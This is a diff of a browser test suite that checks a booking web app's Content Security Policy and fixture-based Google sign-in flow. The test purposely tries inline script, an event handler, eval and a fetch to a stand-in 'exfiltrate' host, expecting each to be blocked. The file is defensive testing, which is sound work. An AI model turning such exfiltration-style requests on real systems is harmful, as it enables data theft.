@@ -17,6 +17,11 @@ before(async () => {
   server = createServer(async (req, res) => {
     try {
       const path = new URL(req.url, 'http://localhost').pathname;
+      if (path === '/csp-probe.js') {
+        res.setHeader('Content-Type', 'text/javascript');
+        res.end("try { window.eval('window.evalRan = true'); window.evalBlocked = false; } catch { window.evalBlocked = true; } window.probeDone = true;");
+        return;
+      }
       if (!/^\/[a-zA-Z0-9_./-]+$/.test(path) || path.includes('..')) throw new Error('path');
       const body = await readFile(new URL('../dist' + path, import.meta.url));
       const ext = path.split('.').pop();
@@ -45,7 +50,7 @@ async function open(t, file) {
     if (url.pathname === '/auth/v1/authorize') {
       const redirect = new URL('https://accounts.google.com/csp-fixture');
       redirect.searchParams.set('return', url.searchParams.get('redirect_to'));
-      return route.fulfill({ status: 302, headers: { location: redirect.href } });
+      return route.fulfill({ contentType: 'text/html', body: `<a id="fixture-google" href="${redirect.href.replaceAll('&', '&amp;')}">Google fixture</a>` });
     }
     const settings = { open_days: [1, 2, 3, 4, 5, 6, 7], opens: '11:00', closes: '20:00', horizon_days: 1, cancel_min: 120, max_active: 2 };
     const data = {
@@ -68,7 +73,7 @@ async function open(t, file) {
   await context.route('https://accounts.google.com/**', route => {
     const callback = new URL(new URL(route.request().url()).searchParams.get('return'));
     callback.hash = 'access_token=fixture-access&refresh_token=fixture-refresh&expires_in=3600';
-    return route.fulfill({ status: 302, headers: { location: callback.href } });
+    return route.fulfill({ contentType: 'text/html', body: `<a id="fixture-return" href="${callback.href.replaceAll('&', '&amp;')}">Approve fixture sign-in</a>` });
   });
   const page = await context.newPage();
   page.setDefaultTimeout(5000);
@@ -101,13 +106,18 @@ for (const file of pages) {
       button.setAttribute('onclick', 'window.handlerRan = true');
       document.body.append(button);
       button.click();
-      let evalBlocked = false;
-      try { window.eval('window.evalRan = true'); } catch { evalBlocked = true; }
+      // DevTools evaluation bypasses CSP's eval restriction. Execute that probe
+      // from an ordinary same-origin script instead of the automation context.
+      const probe = document.createElement('script');
+      probe.src = '/csp-probe.js';
+      document.head.append(probe);
       let foreignFetchBlocked = false;
       try { await fetch('https://example.invalid/exfiltrate'); } catch { foreignFetchBlocked = true; }
-      return { inlineRan: !!window.inlineRan, handlerRan: !!window.handlerRan, evalBlocked, foreignFetchBlocked };
+      return { inlineRan: !!window.inlineRan, handlerRan: !!window.handlerRan, foreignFetchBlocked };
     });
-    assert.deepEqual(result, { inlineRan: false, handlerRan: false, evalBlocked: true, foreignFetchBlocked: true });
+    assert.deepEqual(result, { inlineRan: false, handlerRan: false, foreignFetchBlocked: true });
+    await page.waitForFunction(() => window.probeDone);
+    assert.equal(await page.evaluate(() => window.evalBlocked), true);
     await page.waitForFunction(() => window.cspViolations.includes('connect-src'));
     const violations = await page.evaluate(() => window.cspViolations);
     for (const directive of ['script-src-elem', 'script-src-attr', 'script-src', 'connect-src']) assert.ok(violations.includes(directive), directive);
@@ -134,7 +144,7 @@ for (const file of pages) {
       assert.match((await download).suggestedFilename(), /\.ics$/);
     }
     if (file === 'staff.html') {
-      await page.locator('[data-tab="agenda"]').click();
+      await page.locator('[data-desk-tab="agenda"]').click();
       await page.locator('[data-agenda-add]').waitFor({ state: 'visible' });
       assert.ok(calls.some(call => call.path === '/rest/v1/rpc/staff_agenda'));
       assert.equal(await page.evaluate(async () => (await StaffQR.chooseDecoder()).kind), 'jsqr');
@@ -147,6 +157,8 @@ for (const file of pages) {
       await page.locator('[data-book-btn]').click();
     }
     await page.locator('[data-google]').click();
+    await page.locator('#fixture-google').click();
+    await page.locator('#fixture-return').click();
     await page.waitForURL(origin + '/' + file);
     await page.locator(`[data-view="${view}"]`).waitFor({ state: 'visible' });
     assert.ok(calls.some(call => call.path === '/auth/v1/user'));
